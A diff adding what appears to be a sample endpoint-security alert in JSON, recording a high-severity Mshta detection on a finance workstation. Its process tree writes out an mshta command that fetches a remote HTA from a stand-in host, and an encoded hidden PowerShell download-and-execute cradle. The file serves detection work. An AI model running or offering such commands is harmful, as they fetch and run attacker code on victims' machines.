@@ -1,0 +1,30 @@
+{
+  "alert_id": "cs-2026-05-12-0007421",
+  "timestamp": "2026-05-12T08:42:17Z",
+  "source": "CrowdStrike Falcon",
+  "severity": "high",
+  "tactic": "Defense Evasion",
+  "technique": "T1218.005 - Mshta",
+  "host": {
+    "hostname": "WS-FINANCE-042",
+    "os": "Windows 10 Enterprise 22H2",
+    "user": "j.dupont"
+  },
+  "process_tree": [
+    {
+      "pid": 4812,
+      "name": "mshta.exe",
+      "cmdline": "mshta.exe https://cdn-update-93.example.com/u.hta"
+    },
+    {
+      "pid": 5104,
+      "name": "powershell.exe",
+      "cmdline": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAA="
+    }
+  ],
+  "network": {
+    "destination_ip": "185.199.108.42",
+    "destination_port": 443,
+    "domain": "cdn-update-93.example.com"
+  }
+}
